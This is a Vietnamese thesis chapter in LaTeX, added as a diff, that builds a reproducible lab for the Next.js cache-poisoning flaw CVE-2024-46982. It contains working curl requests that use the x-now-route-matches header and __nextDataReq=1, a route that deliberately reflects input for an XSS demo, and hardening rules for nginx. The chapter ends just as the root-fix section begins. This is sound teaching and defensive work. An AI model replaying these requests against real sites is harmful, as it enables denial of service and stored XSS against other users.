@@ -1,0 +1,678 @@
+\chapter{Next.js, cache, and chains: the stale elixir}
+\label{chap:nextjs-stale-elixir}
+
+\section*{Tóm tắt điều hành}
+
+Chương này nghiên cứu CVE-2024-46982, một lỗ hổng đầu độc cache trong Next.js tự host, ảnh hưởng đến Pages Router khi route không động và được render phía máy chủ. Lỗi cốt lõi không phải side channel dựa trên thời gian mà là một \emph{khoảng hở logic}: với input được chế tạo, request đáng lẽ không được cache lại bị phân loại nhầm là có thể cache, khiến framework trả chính sách cacheable cho nội dung vốn phải được bảo vệ bằng \texttt{no-store}. Trong nghiên cứu gốc, việc phân loại sai này được nối với cơ chế data request, làm JSON \texttt{pageProps} có thể bị cache rồi phát lại cho người truy cập sau đó, dẫn đến từ chối dịch vụ; nếu input do attacker kiểm soát được phản chiếu vào response, chuỗi này còn có thể dẫn đến cross-site scripting lưu trữ. Nghiên cứu được xếp thứ bảy trong Top 10 Web Hacking Techniques of 2025 của PortSwigger, một tín hiệu hữu ích về tác động và tính mới; tuy nhiên cơ chế kỹ thuật phải dựa trên bài viết gốc, advisory chính thức và tài liệu framework. \cite{portswigger-top10-2025,allam-stale-elixir-2025,nextjs-ghsa-gp8f-8m3g-qvj9,nextjs-self-hosting}
+
+Chương này chuyển nghiên cứu công khai thành micro-lab có thể tái lập cho luận văn. Lab pin một bản dựng Next.js có lỗ hổng và một bản đã vá, dùng stack DNS/PKI/gateway cục bộ, đồng thời tách phần tái lập cơ chế nội bộ của framework khỏi edge-cache profile tùy chọn. Thiết kế thực nghiệm có bốn checkpoint: hành vi cache cơ sở, tái lập lỗ hổng, tái lập trên bản vá và hardening theo chiều sâu. Chương cũng phân biệt \emph{bản vá gốc} với \emph{phòng thủ theo chiều sâu}: bản vá gốc là nâng cấp Next.js lên phiên bản đã vá, còn việc lọc header ở proxy và kiểm soát cache theo từng route chỉ là biện pháp bổ sung để giảm bề mặt tấn công, không thay thế bản vá của nhà cung cấp. \cite{nextjs-ghsa-gp8f-8m3g-qvj9,allam-stale-elixir-2025,nextjs-self-hosting}
+
+\section{Mô tả vấn đề và mô hình đe dọa}
+
+\subsection{Phát biểu vấn đề}
+
+Lỗ hổng được nghiên cứu trong chương là lỗi đầu độc cache của Next.js tự host. Theo advisory chính thức, một HTTP request được chế tạo có thể đầu độc cache của route SSR không động trong Pages Router, ép Next.js coi route đó là có thể cache và khiến framework trả \texttt{Cache-Control: s-maxage=1, stale-while-revalidate}. Advisory giới hạn tập phiên bản bị ảnh hưởng ở Next.js \texttt{>=13.5.1,<13.5.7} và \texttt{>=14.0.0,<14.2.10}; điều kiện tiên quyết là Pages Router và route SSR không động. Triển khai chỉ dùng App Router và triển khai trên Vercel được mô tả là không bị ảnh hưởng. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+
+Bài viết gốc của Rachid Allam xem lỗi này là một trường hợp đặc biệt nghiêm trọng của \emph{đầu độc cache nội bộ}. Khác với web cache poisoning cổ điển, cache trọng yếu trong đường tấn công cốt lõi là cơ chế cache nội bộ của chính framework, nên khai thác không cần CDN hay cache reverse proxy riêng. Tính chất này quan trọng cả về mức độ nghiêm trọng lẫn giá trị sư phạm: attacker khai thác ngữ nghĩa phân loại route và cache của framework, không chỉ lợi dụng một edge cache cấu hình sai. Tóm tắt của PortSwigger nhấn mạnh đúng điểm này khi mô tả nghiên cứu là một biến thể đầu độc cache nội bộ dễ bị bỏ sót nhưng đáng ngại ngay trong lõi Next.js. \cite{allam-stale-elixir-2025,portswigger-top10-2025}
+
+\subsection{Mô hình đe dọa}
+
+Mô hình đe dọa của lab được cố ý giới hạn và cụ thể.
+
+\begin{itemize}[leftmargin=1.5em]
+  \item Mục tiêu chạy ứng dụng Next.js tự host, không chạy trên Vercel, và công khai ít nhất một route Pages Router không động, cài đặt bằng \texttt{getServerSideProps}. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+  \item Attacker có thể gửi HTTP request chế tạo trực tiếp đến ứng dụng qua đường reverse proxy thông thường; bước đầu độc cache không đòi hỏi đặc quyền hay tương tác của người dùng. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+  \item Attacker không cần tầng cache bên ngoài để tái lập cơ chế cốt lõi vì cache liên quan là cache nội bộ của framework. \cite{allam-stale-elixir-2025}
+  \item Một nạn nhân gửi request thông thường đến cùng route sau đó và nhận representation đã bị đầu độc nếu cache entry được phát lại. \cite{allam-stale-elixir-2025}
+  \item Stored XSS là \emph{có điều kiện}, không tự động xảy ra: dữ liệu request do attacker kiểm soát phải được phản chiếu vào SSR response hoặc \texttt{pageProps} sinh ra. \cite{allam-stale-elixir-2025}
+\end{itemize}
+
+Chương mô hình hóa tấn công ở mức \emph{chọn response phụ thuộc trạng thái và phát lại có thể quan sát bởi attacker}. Trừu tượng này nhất quán với literature rộng hơn về suy luận trạng thái cross-origin, dù cơ chế ở đây không phải browser timing leak mà là lỗi phân loại cache phía server. Theo ngôn ngữ COSI, attacker khiến endpoint mục tiêu tạo hành vi phía sau khác nhau tùy trạng thái request rồi quan sát một hiệu ứng phân biệt; tại đây hiệu ứng đó là shared response bị đầu độc chứ không phải chênh lệch thời gian. \cite{cosi-xsleaks-ndss2020}
+
+\subsection{Các giả định được đánh dấu rõ ràng}
+
+Các mục sau là giả định thiết kế của chương luận văn, không phải khẳng định từ advisory.
+
+\begin{itemize}[leftmargin=1.5em]
+  \item \textbf{A1.} Luận văn dùng skeleton repository micro-lab lặp lại gồm \texttt{docker-compose.yml}, \texttt{victim/}, \texttt{infra/}, \texttt{defense/}, \texttt{tests/}, \texttt{guide.md}, \texttt{docs/} dùng chung và \texttt{scripts/} dùng chung.
+  \item \textbf{A2.} Lab pin Node.js 20 LTS để tái lập. Đây là lựa chọn ổn định của lab, không phải điều kiện do advisory nêu ra.
+  \item \textbf{A3.} Lab dùng TLS gateway và CA cục bộ để giữ origin, cookie và logging gần với thực tế nhưng không cần cấu hình lại máy host.
+  \item \textbf{A4.} Profile tái lập cốt lõi tắt cache proxy bên ngoài để thí nghiệm cô lập cơ chế nội bộ của framework trước khi đưa vào edge-cache chain tùy chọn.
+\end{itemize}
+
+\section{Cơ chế kỹ thuật}
+
+\subsection{Điểm thất bại}
+
+Theo hành vi được tài liệu hóa, các trang render động trong Next.js phải trả:
+
+\begin{equation}
+\mathrm{CC}_{\text{dynamic}}
+=
+\texttt{private, no-cache, no-store, max-age=0, must-revalidate},
+\label{eq:dynamic-cc}
+\end{equation}
+
+trong khi Incremental Static Regeneration trả chính sách shared cache dựa trên \texttt{s-maxage} và \texttt{stale-while-revalidate}. \cite{nextjs-self-hosting}
+
+Advisory và bài viết gốc cho thấy các phiên bản có lỗ hổng có thể bị ép coi một request Pages Router SSR bị ảnh hưởng là cacheable. Trong phân tích gốc, điều kiện nội bộ then chốt được thỏa mãn khi request có header \texttt{x-now-route-matches}. Khi điều kiện này đúng, request có thể bị xử lý như thuộc static-generation path, làm chính sách response chuyển từ Phương trình~\ref{eq:dynamic-cc} sang chính sách cacheable được bài viết ghi nhận là:
+
+\begin{equation}
+\mathrm{CC}_{\text{poisoned}}
+=
+\texttt{s-maxage=1, stale-while-revalidate}.
+\label{eq:poisoned-cc}
+\end{equation}
+
+Đây là \emph{khoảng hở logic} trung tâm: route vẫn động về mặt ngữ nghĩa, nhưng framework lại trả chính sách cache của route cacheable. \cite{allam-stale-elixir-2025,nextjs-ghsa-gp8f-8m3g-qvj9,nextjs-self-hosting}
+
+\subsection{Chuỗi nhân quả}
+
+Với route bị ảnh hưởng $\rho$ và request $q$, gọi $\Gamma(\rho,q)$ là hàm phân loại route nội bộ của framework:
+
+\begin{equation}
+\Gamma(\rho,q) \in \{\mathrm{SSR},\mathrm{SSG}\}.
+\end{equation}
+
+Bất biến mong muốn của route Pages Router SSR không động là:
+
+\begin{equation}
+\rho \in \mathrm{PagesSSR}_{\text{non-dynamic}}
+\Longrightarrow
+\Gamma(\rho,q)=\mathrm{SSR}
+\Longrightarrow
+\mathrm{CC}(q)=\mathrm{CC}_{\text{dynamic}}.
+\label{eq:intended}
+\end{equation}
+
+Hành vi có lỗ hổng là:
+
+\begin{equation}
+q \models \texttt{x-now-route-matches}
+\Longrightarrow
+\Gamma(\rho,q)=\mathrm{SSG}
+\Longrightarrow
+\mathrm{CC}(q)=\mathrm{CC}_{\text{poisoned}}.
+\label{eq:vulnerable}
+\end{equation}
+
+Để đạt được việc phát lại có tính phá hoại như nghiên cứu gốc minh họa, attacker kết hợp việc đổi phân loại này với data-request trigger. Gọi $\Delta(q)$ là việc request có được xử lý như data request và vì vậy trả \texttt{pageProps} đã tuần tự hóa thay cho HTML page shell thông thường hay không. Trong bài viết, một cơ chế là URL parameter nội bộ \texttt{\_\_nextDataReq=1}. Toàn bộ chuỗi có thể viết là:
+
+\begin{equation}
+q \models
+\big(
+\texttt{x-now-route-matches}
+\wedge
+\texttt{\_\_nextDataReq=1}
+\big)
+\Longrightarrow
+\Delta(q)=1
+\Longrightarrow
+\text{cache(JSON pageProps cho } \rho \text{)}
+\Longrightarrow
+\text{các request thông thường sau đó tới } \rho \text{ nhận nội dung đã bị đầu độc}.
+\label{eq:full-chain}
+\end{equation}
+
+Phương trình~\ref{eq:full-chain} cho thấy vì sao hiện tượng này không chỉ là ``cache không đúng'' một cách trừu tượng. Nó là sự kết hợp của hai hành vi: phân loại route sai và chuyển đổi dạng response. Bài viết gốc cũng nêu một điểm giới hạn quan trọng: thành phần \texttt{\_\_nextDataReq} là một phần của chuỗi khai thác, nhưng không phải lõi của CVE được vá. \cite{allam-stale-elixir-2025}
+
+\subsection{Vì sao đây không chủ yếu là side channel thời gian}
+
+Nhãn khái niệm phù hợp nhất cho cơ chế cốt lõi là \emph{khoảng hở logic kèm phát lại dùng chung}, không phải timing oracle. Attacker không suy luận trạng thái bằng cách đo độ trễ tinh vi; thay vào đó, attacker thay đổi cách server phân loại request để representation vốn dành cho một loại request có thể được phát lại cho các request sau. Vì vậy observable là trực tiếp và có ngữ nghĩa: client đến sau nhận body hoặc chế độ render không đúng. Literature về COSI vẫn hữu ích như công cụ mô hình hóa vì nó tách \emph{hành vi phụ thuộc trạng thái} khỏi \emph{observable} mà attacker dùng để chứng minh hành vi đó. Ở đây observable là body và tập header của response đã bị đầu độc. \cite{cosi-xsleaks-ndss2020}
+
+\subsection{Các lớp tác động}
+
+Advisory xếp lỗi ở mức nghiêm trọng cao và nhấn mạnh tác động đến khả dụng. Nghiên cứu gốc bổ sung hai điểm quan trọng. Thứ nhất, khi attacker đầu độc route để JSON \texttt{pageProps} được phát lại thay cho HTML page mong đợi, kết quả là từ chối dịch vụ ở mức route. Thứ hai, nếu dữ liệu request do attacker kiểm soát được phản chiếu vào SSR response, route bị đầu độc có thể về sau được phục vụ với \texttt{text/html}, biến việc phát lại thành stored XSS. Bước thứ hai là \emph{chuỗi có điều kiện}: nó phụ thuộc vào việc ứng dụng phản chiếu dữ liệu, không chỉ vào lỗi framework. \cite{nextjs-ghsa-gp8f-8m3g-qvj9,allam-stale-elixir-2025}
+
+\subsection{So sánh hành vi}
+
+\begin{table}[H]
+\centering
+\caption{So sánh ngắn gọn giữa hành vi có lỗ hổng và đã vá}
+\label{tab:vuln-fixed-compare}
+\begin{tabular}{|p{3.8cm}|p{4.8cm}|p{4.8cm}|}
+\hline
+\textbf{Thuộc tính} & \textbf{Profile có lỗ hổng} & \textbf{Profile đã vá} \\
+\hline
+Phiên bản framework & Next.js 14.2.9 & Next.js 14.2.10 \\
+\hline
+Loại route bị ảnh hưởng & Pages Router SSR không động & Cùng route, đã được vá \\
+\hline
+Request chế tạo có \texttt{x-now-route-matches} & Có thể ép hành vi cacheable & Không được phép ép hành vi cacheable \\
+\hline
+Chính sách động thông thường mong đợi & Baseline \texttt{no-store}, nhưng có thể bị đổi & Giữ nguyên \texttt{no-store} \\
+\hline
+Phát lại đã đầu độc đến client thông thường & Quan sát được ở CP2 & Phải biến mất ở CP3 \\
+\hline
+Biện pháp chính thức & Không áp dụng & Nâng cấp là bản vá gốc \\
+\hline
+\end{tabular}
+\end{table}
+
+\section{Thiết kế lab}
+
+\subsection{Kiến trúc}
+
+Lab được thiết kế như một micro-lab Docker hóa. \emph{Profile cốt lõi} tái lập lỗi nội bộ framework mà không có cache reverse proxy nào. \emph{Edge-cache profile tùy chọn} có thể được bật sau để dạy về khuếch đại và sai sót cache key, nhưng cố ý không thuộc phần tái lập cốt lõi vì bài viết gốc nhấn mạnh cache bị ảnh hưởng là cache nội bộ của framework. \cite{allam-stale-elixir-2025}
+
+\begin{figure}[H]
+\centering
+\begin{tikzpicture}[>=stealth, every node/.style={font=\small, align=center}]
+  \node[draw, rounded corners, minimum width=2.8cm, minimum height=1.0cm] (host) at (0,1.5) {Trình duyệt host\\\texttt{127.0.0.1:6080}};
+  \node[draw, rounded corners, minimum width=3.0cm, minimum height=1.0cm] (browser) at (4.0,1.5) {Container trình duyệt\\noVNC tùy chọn};
+  \node[draw, rounded corners, minimum width=2.6cm, minimum height=1.0cm] (dns) at (4.0,-1.1) {CoreDNS\\zone cục bộ};
+  \node[draw, rounded corners, minimum width=3.0cm, minimum height=1.0cm] (gw) at (8.0,1.5) {TLS gateway\\tắt proxy cache};
+  \node[draw, rounded corners, minimum width=3.2cm, minimum height=1.0cm] (att) at (12.2,3.0) {Attacker / harness\\\texttt{attacker.test}};
+  \node[draw, rounded corners, minimum width=3.2cm, minimum height=1.0cm] (vuln) at (12.2,1.5) {Victim (có lỗ hổng)\\\texttt{vuln.victim.test}};
+  \node[draw, rounded corners, minimum width=3.2cm, minimum height=1.0cm] (fixed) at (12.2,0.0) {Victim (đã vá)\\\texttt{fixed.victim.test}};
+  \node[draw, rounded corners, minimum width=3.2cm, minimum height=1.0cm] (obs) at (8.0,-2.3) {Observer\\bằng chứng thô};
+
+  \draw[->] (host) -- node[above]{VNC/web} (browser);
+  \draw[->] (browser) -- node[above]{HTTPS} (gw);
+  \draw[->] (browser) -- node[left]{DNS} (dns);
+  \draw[->] (gw) -- (att);
+  \draw[->] (gw) -- (vuln);
+  \draw[->] (gw) -- (fixed);
+  \draw[->, dashed] (gw) -- (obs);
+  \draw[->, dashed] (vuln) -- (obs);
+  \draw[->, dashed] (fixed) -- (obs);
+\end{tikzpicture}
+\caption{Topology của profile cốt lõi của lab}
+\label{fig:lab-topology}
+\end{figure}
+
+\paragraph{Hostname theo giả định.}
+Lab dùng các hostname sau:
+
+\begin{itemize}[leftmargin=1.5em]
+  \item \texttt{attacker.test}
+  \item \texttt{vuln.victim.test}
+  \item \texttt{fixed.victim.test}
+\end{itemize}
+
+CA cục bộ ký certificate có Subject Alternative Names bao phủ các host này. Đây là lựa chọn nhằm bảo đảm khả năng tái lập của lab.
+
+\subsection{Bố cục repository}
+
+\begin{verbatim}
+/labs/
+`-- lab07-nextjs-cache-chains/
+    |-- docker-compose.yml
+    |-- victim/
+    |   |-- common/
+    |   |   |-- pages/
+    |   |   |   |-- dashboard.tsx
+    |   |   |   |-- xss-demo.tsx
+    |   |   |   |-- blog/
+    |   |   |   |   `-- [slug].tsx
+    |   |   |   `-- isr-control.tsx
+    |   |   |-- app/
+    |   |   |   `-- app-control/
+    |   |   |       `-- page.tsx
+    |   |   `-- next.config.js
+    |   |-- vulnerable/
+    |   `-- patched/
+    |-- infra/
+    |   |-- gateway/
+    |   |-- dns/
+    |   |-- pki/
+    |   |-- attacker/
+    |   |-- browser/
+    |   |-- novnc/
+    |   |-- observer/
+    |   `-- edge-cache/
+    |-- defense/
+    |   |-- compose.hardened.yml
+    |   `-- nginx-hardened.conf
+    |-- tests/
+    |   |-- unit/
+    |   |-- integration/
+    |   |-- browser/
+    |   |-- regression/
+    |   `-- fixtures/
+    `-- guide.md
+
+/docs/
+|-- glossary.md
+`-- setup-lab-env.md
+
+/scripts/
+|-- lab07-up.sh
+|-- lab07-reset.sh
+|-- lab07-clean.sh
+|-- lab07-secure.sh
+|-- lab07-test.sh
+`-- lab07-collect-evidence.sh
+\end{verbatim}
+
+\paragraph{Giả định.}
+Bố cục trên phù hợp với cấu trúc micro-lab lặp lại của luận văn, không phải cấu trúc do advisory quy định.
+
+\subsection{Phiên bản được pin và điều kiện ứng dụng}
+
+Advisory chính thức xác định các phiên bản đã vá là 13.5.7 và 14.2.10, đồng thời khuyến nghị nâng cấp dù lỗi có tái lập được cục bộ hay không. Vì vậy lab pin:
+
+\begin{itemize}[leftmargin=1.5em]
+  \item \textbf{Image có lỗ hổng:} \texttt{next@14.2.9}
+  \item \textbf{Image đã vá:} \texttt{next@14.2.10}
+\end{itemize}
+
+Cả hai image được build và chạy ở chế độ production:
+
+\begin{verbatim}
+npm ci
+npm run build
+npm run start
+\end{verbatim}
+
+\noindent thay vì chạy bằng \texttt{next dev}. Build phải pin lockfile thay vì dựa vào version range. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+
+\subsection{Các route bắt buộc}
+
+\paragraph{Route bị ảnh hưởng: Pages Router SSR không động.}
+Đây là route mục tiêu cốt lõi:
+
+\begin{verbatim}
+// victim/common/pages/dashboard.tsx
+import type { GetServerSideProps, InferGetServerSidePropsType } from "next";
+import crypto from "node:crypto";
+
+type Props = {
+  renderId: string;
+  marker: string;
+};
+
+export const getServerSideProps: GetServerSideProps<Props> = async ({ req }) => {
+  const raw = req.headers["x-lab-marker"];
+  const marker = Array.isArray(raw) ? raw[0] : (raw ?? "NORMAL");
+  return {
+    props: {
+      renderId: crypto.randomUUID(),
+      marker,
+    },
+  };
+};
+
+export default function Dashboard(
+  { renderId, marker }: InferGetServerSidePropsType<typeof getServerSideProps>
+) {
+  return (
+    <main>
+      <h1>Private dashboard</h1>
+      <p id="render-id">{renderId}</p>
+      <p id="marker">{marker}</p>
+    </main>
+  );
+}
+\end{verbatim}
+
+Route này thỏa hình dạng bị ảnh hưởng theo advisory: một trang Pages Router SSR không động, tương tự \texttt{pages/dashboard.tsx} chứ không phải \texttt{pages/blog/[slug].tsx}. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+
+\paragraph{Đối chứng âm: Pages Router SSR động.}
+\begin{verbatim}
+// victim/common/pages/blog/[slug].tsx
+import crypto from "node:crypto";
+
+export async function getServerSideProps() {
+  return { props: { renderId: crypto.randomUUID() } };
+}
+
+export default function DynamicControl({ renderId }: { renderId: string }) {
+  return <div id="render-id">{renderId}</div>;
+}
+\end{verbatim}
+
+\paragraph{Đối chứng dương về cache: ISR.}
+\begin{verbatim}
+// victim/common/pages/isr-control.tsx
+export async function getStaticProps() {
+  return {
+    props: { generatedAt: new Date().toISOString() },
+    revalidate: 10,
+  };
+}
+
+export default function IsrControl({ generatedAt }: { generatedAt: string }) {
+  return <div id="generated-at">{generatedAt}</div>;
+}
+\end{verbatim}
+
+Route này giúp sinh viên so sánh chính sách cache ISR hợp lệ với việc chuyển chính sách bất hợp lệ do đường có lỗ hổng gây ra. Next.js đã tài liệu hóa sự khác biệt giữa dynamic route và chính sách cache ISR. \cite{nextjs-self-hosting}
+
+\paragraph{Đối chứng âm: App Router.}
+\begin{verbatim}
+// victim/common/app/app-control/page.tsx
+import crypto from "node:crypto";
+export const dynamic = "force-dynamic";
+
+export default function AppControl() {
+  return <div id="render-id">{crypto.randomUUID()}</div>;
+}
+\end{verbatim}
+
+Advisory nêu rõ lỗi không ảnh hưởng đến triển khai chỉ dùng App Router. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+
+\paragraph{Demo XSS có điều kiện (tùy chọn).}
+\begin{verbatim}
+// victim/common/pages/xss-demo.tsx
+export async function getServerSideProps({ req }: any) {
+  const ua = req.headers["user-agent"] ?? "NORMAL";
+  return { props: { reflectedValue: ua } };
+}
+
+export default function XssDemo({ reflectedValue }: { reflectedValue: string }) {
+  return (
+    <main>
+      <h1>XSS chain demonstration</h1>
+      <p>{reflectedValue}</p>
+    </main>
+  );
+}
+\end{verbatim}
+
+Route này không thuộc bằng chứng cốt lõi của CVE. Nó chỉ tồn tại để tái lập chuỗi stored XSS \emph{có điều kiện} được bài viết gốc thảo luận. \cite{allam-stale-elixir-2025}
+
+\subsection{Điều kiện gateway, DNS và PKI}
+
+Profile cốt lõi phải giữ proxy caching ở trạng thái \emph{tắt}. Nếu đưa edge cache vào trước khi chứng minh cơ chế nội bộ framework, sinh viên không thể biết việc đầu độc xảy ra trong Next.js hay trong proxy. Việc tách này đi thẳng từ bài viết gốc, vốn nêu cache bị ảnh hưởng trong phần CVE là cache nội bộ của framework. \cite{allam-stale-elixir-2025}
+
+Chính sách gateway tối thiểu là:
+
+\begin{verbatim}
+server {
+    listen 443 ssl;
+    server_name vuln.victim.test;
+
+    ssl_certificate     /certs/lab.crt;
+    ssl_certificate_key /certs/lab.key;
+
+    location / {
+        proxy_pass http://victim-vulnerable:3000;
+        proxy_http_version 1.1;
+        proxy_set_header Host $host;
+        proxy_set_header X-Forwarded-Proto https;
+        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+
+        # Profile cốt lõi: chuyển tiếp input request được chế tạo tới app.
+        proxy_set_header x-now-route-matches $http_x_now_route_matches;
+
+        # Profile cốt lõi: không đưa proxy caching vào thí nghiệm.
+        proxy_no_cache 1;
+        proxy_cache_bypass 1;
+
+        add_header X-Lab-Gateway-Cache "BYPASS" always;
+    }
+}
+\end{verbatim}
+
+Profile đã vá dùng cùng hành vi gateway trong CP3. Điều này quan trọng: nếu gateway chỉ lọc header đầu vào ở profile đã vá, thí nghiệm sẽ đánh đồng bản vá framework với bộ lọc phía proxy.
+
+\subsection{Quy trình tái lập}
+
+\subsubsection*{CP1: Hành vi cache cơ sở}
+
+Mục tiêu của CP1 là dạy sinh viên hành vi Next.js \emph{phải có} trước khi thử bất kỳ cuộc tấn công nào.
+
+\paragraph{Bước 1: Khởi động lab.}
+\begin{verbatim}
+./scripts/lab07-up.sh
+\end{verbatim}
+
+\paragraph{Bước 2: Kiểm tra SSR động cơ sở trên mục tiêu có lỗ hổng.}
+\begin{verbatim}
+curl -k -i https://vuln.victim.test/dashboard
+curl -k -i https://vuln.victim.test/dashboard
+\end{verbatim}
+
+Quan sát mong đợi:
+
+\begin{itemize}[leftmargin=1.5em]
+  \item \texttt{Cache-Control: private, no-cache, no-store, max-age=0, must-revalidate}
+  \item hai giá trị \texttt{renderId} khác nhau
+\end{itemize}
+
+Kết quả này khớp với hành vi đã được tài liệu hóa cho trang động. \cite{nextjs-self-hosting}
+
+\paragraph{Bước 3: Kiểm tra đối chứng ISR.}
+\begin{verbatim}
+curl -k -i https://vuln.victim.test/isr-control
+\end{verbatim}
+
+Quan sát mong đợi:
+
+\begin{itemize}[leftmargin=1.5em]
+  \item \texttt{Cache-Control} có \texttt{s-maxage} và \texttt{stale-while-revalidate}
+\end{itemize}
+
+Đây là đường đối chứng để sinh viên so sánh với SSR route đã bị đầu độc. \cite{nextjs-self-hosting}
+
+\paragraph{Bước 4: Kiểm tra các đối chứng âm.}
+\begin{verbatim}
+curl -k -i https://vuln.victim.test/blog/test-slug
+curl -k -i https://vuln.victim.test/app-control
+\end{verbatim}
+
+\subsubsection*{CP2: Tái lập trên phiên bản có lỗ hổng}
+
+CP2 gồm hai phần: đổi phân loại và chuỗi phát lại.
+
+\paragraph{Bước 1: Reset service có lỗ hổng và xóa bằng chứng.}
+\begin{verbatim}
+./scripts/lab07-reset.sh
+\end{verbatim}
+
+Về nội bộ, script này phải tạo lại container ứng dụng có lỗ hổng để xóa framework cache. Chỉ xóa trạng thái trình duyệt là không đủ vì cache liên quan nằm ở phía server.
+
+\paragraph{Bước 2: Minh họa việc đổi phân loại.}
+\begin{verbatim}
+curl -k -i \
+  https://vuln.victim.test/dashboard \
+  -H 'x-now-route-matches: 1'
+\end{verbatim}
+
+Trong profile có lỗ hổng, sinh viên phải tìm tín hiệu cacheability bất thường mà bài viết và advisory đã mô tả. Advisory nêu rằng request được chế tạo có thể khiến Next.js trả \texttt{s-maxage=1, stale-while-revalidate} cho route vốn không được cache; bài viết gốc xác định \texttt{x-now-route-matches} là trigger thực tế dùng trong phân tích. \cite{nextjs-ghsa-gp8f-8m3g-qvj9,allam-stale-elixir-2025}
+
+\paragraph{Bước 3: Đầu độc representation bằng chuỗi data request.}
+\begin{verbatim}
+curl -k -i \
+  'https://vuln.victim.test/dashboard?__nextDataReq=1' \
+  -H 'x-now-route-matches: 1' \
+  -H 'x-lab-marker: LAB-POISON-001'
+\end{verbatim}
+
+Bài viết gốc giải thích rõ sự phân vai: \texttt{\_\_nextDataReq=1} biến request thành data request, còn \texttt{x-now-route-matches} khiến nó được xử lý là cacheable. Kết quả là JSON \texttt{pageProps} có thể bị cache cho route. \cite{allam-stale-elixir-2025}
+
+\paragraph{Bước 4: Request route bình thường từ client thứ hai.}
+\begin{verbatim}
+curl -k -i https://vuln.victim.test/dashboard
+\end{verbatim}
+
+Tái lập thành công là khi response bình thường đến sau làm lộ marker đã bị đầu độc hoặc cho thấy nhầm lẫn representation, chẳng hạn phát lại dữ liệu route dạng JSON ở nơi sinh viên mong đợi giao diện HTML thông thường. Bài viết gốc báo cáo đúng dạng DoS này: JSON object đã cache được trả thay cho nội dung trang. \cite{allam-stale-elixir-2025}
+
+\paragraph{Xác nhận bằng trình duyệt (tùy chọn).}
+\begin{verbatim}
+npx playwright test tests/browser/dashboard-poison.spec.ts
+\end{verbatim}
+
+Ví dụ kiểm tra bằng Playwright:
+
+\begin{verbatim}
+import { test, expect } from '@playwright/test';
+
+test('normal route should show poisoned marker in vulnerable mode', async ({ page }) => {
+  await page.goto('https://vuln.victim.test/dashboard');
+  await expect(page.locator('#marker')).toContainText('LAB-POISON-001');
+});
+\end{verbatim}
+
+\subsubsection*{CP3: Tái lập trên phiên bản đã vá}
+
+\paragraph{Bước 1: Chạy profile đã vá với cùng hành vi gateway.}
+\begin{verbatim}
+./scripts/lab07-secure.sh
+\end{verbatim}
+
+\paragraph{Bước 2: Phát lại các request chế tạo tương tự vào mục tiêu đã vá.}
+\begin{verbatim}
+curl -k -i \
+  https://fixed.victim.test/dashboard \
+  -H 'x-now-route-matches: 1'
+
+curl -k -i \
+  'https://fixed.victim.test/dashboard?__nextDataReq=1' \
+  -H 'x-now-route-matches: 1' \
+  -H 'x-lab-marker: LAB-POISON-001'
+
+curl -k -i \
+  https://fixed.victim.test/dashboard
+\end{verbatim}
+
+Kết quả mong đợi là route động bình thường vẫn không bị đầu độc trong phiên bản đã vá. Advisory xác định nâng cấp lên 14.2.10 hoặc mới hơn là biện pháp chính thức và nêu rằng không có workaround chính thức hay được khuyến nghị. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+
+\subsubsection*{CP4: Hardening theo chiều sâu}
+
+CP4 tồn tại để tách \emph{bản vá gốc} khỏi \emph{biện pháp bổ sung}. Chỉ được chạy CP4 \emph{sau khi} CP3 đã cho thấy framework đã vá kháng được các request chế tạo tương tự.
+
+Overlay gateway hardened có thể lọc các header nội bộ và từ chối việc vô tình hoặc đáng ngờ sử dụng route-shaping parameter nội bộ trên các route không bao giờ được xử lý chúng:
+
+\begin{verbatim}
+# defense/nginx-hardened.conf
+proxy_set_header x-now-route-matches "";
+proxy_set_header x-invoke-status "";
+proxy_set_header x-invoke-error "";
+
+if ($arg___nextDataReq != "") {
+    return 400;
+}
+\end{verbatim}
+
+Chương xem các rule này là \emph{giả định phòng thủ theo chiều sâu}. Chúng là hardening hợp lý cho lab và một số triển khai tự host, nhưng không được trình bày như bản vá chính thức vì advisory nêu rõ hành động khuyến nghị là vá và không có workaround chính thức hay được khuyến nghị. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+
+\subsection{Bằng chứng cần thu thập}
+
+Mỗi lần chạy phải tạo một gói kết quả có phiên bản:
+
+\begin{verbatim}
+evidence/
+|-- manifest.json
+|-- cp1/
+|   |-- dashboard-baseline-1.txt
+|   |-- dashboard-baseline-2.txt
+|   |-- isr-control.txt
+|   `-- controls.txt
+|-- cp2/
+|   |-- flip-request.txt
+|   |-- poison-request.txt
+|   |-- poison-response.txt
+|   |-- victim-normal-response.txt
+|   `-- body-hashes.json
+|-- cp3/
+|   `-- ...
+|-- cp4/
+|   `-- ...
+`-- logs/
+    |-- gateway.jsonl
+    |-- vulnerable-next.log
+    `-- patched-next.log
+\end{verbatim}
+
+Manifest tối thiểu phải bao gồm:
+
+\begin{verbatim}
+{
+  "vulnerableNextVersion": "14.2.9",
+  "patchedNextVersion": "14.2.10",
+  "nodeVersion": "20.x (giả định)",
+  "gatewayCache": "tắt trong profile cốt lõi",
+  "edgeCacheProfile": false,
+  "gitCommit": "<commit hash>"
+}
+\end{verbatim}
+
+\subsection{Script}
+
+Các script phải có contract hẹp và có thể tái lập.
+
+\begin{itemize}[leftmargin=1.5em]
+  \item \texttt{lab07-up.sh}: build hoặc pull image đã pin và khởi động profile cốt lõi có lỗ hổng.
+  \item \texttt{lab07-reset.sh}: tạo lại app container có lỗ hổng và xóa output của observer.
+  \item \texttt{lab07-clean.sh}: xóa PKI, container và volume được sinh liên quan tới lab.
+  \item \texttt{lab07-secure.sh}: khởi động profile đã vá.
+  \item \texttt{lab07-test.sh}: chạy kiểm tra unit, integration, regression và trình duyệt tùy chọn.
+  \item \texttt{lab07-collect-evidence.sh}: đóng gói cây bằng chứng thành một artifact.
+\end{itemize}
+
+\section{Phòng thủ và giảm thiểu}
+
+\subsection{Bản vá gốc}
+
